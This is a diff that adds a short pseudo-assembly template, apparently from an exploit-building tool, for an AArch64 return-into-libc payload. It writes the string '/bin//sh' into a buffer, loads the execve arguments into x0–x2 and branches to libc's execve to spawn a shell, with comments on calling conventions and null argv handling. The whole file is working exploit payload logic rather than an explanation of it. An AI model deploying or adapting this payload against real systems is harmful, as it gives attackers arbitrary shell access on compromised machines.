@@ -1,0 +1,30 @@
+; execve("/bin//sh", NULL, NULL) via a call into libc's execve()
+;
+;   int execve(const char *pathname, char *const argv[], char *const envp[]);
+;
+; Return-into-libc: glibc's execve is an ordinary C function (a thin wrapper
+; around the execve syscall, AArch64 #221 / 0xdd), so we follow the AAPCS64
+; convention -- arg1=x0, arg2=x1, arg3=x2 -- then branch to it.
+; argv=NULL and envp=NULL is the minimal invocation; Linux still accepts a NULL
+; argv (deprecated), so the new image gets no args/env. For a normal shell,
+; point x1 at an in-memory {&path, NULL} array instead.
+; execve returns only on error, so a plain `br` (no link register) is enough.
+
+; '//bin/sh\0' setup: write the path string into a writable buffer
+lc(REG1)         ; REG1 <- "/bin//sh"   (8 bytes)
+lc(REG2)         ; REG2 <- &buf
+st(REG2, REG1)   ; [buf] <- "/bin//sh"
+free(REG1)
+free(REG2)
+lc(REG1)         ; REG1 <- 0            (NUL terminator qword)
+lc(REG2)         ; REG2 <- &buf+8
+st(REG2, REG1)   ; [buf+8] <- 0
+free(REG1)
+free(REG2)
+
+; execve(path, NULL, NULL)
+lc(x0)           ; x0 <- &buf      path
+lc(x1)           ; x1 <- 0         argv = NULL
+lc(x2)           ; x2 <- 0         envp = NULL
+lc(REG1)         ; REG1 <- &execve   libc symbol address
+raw([br], [REG1], [], [REG1, x0, x1, x2])      ; br execve
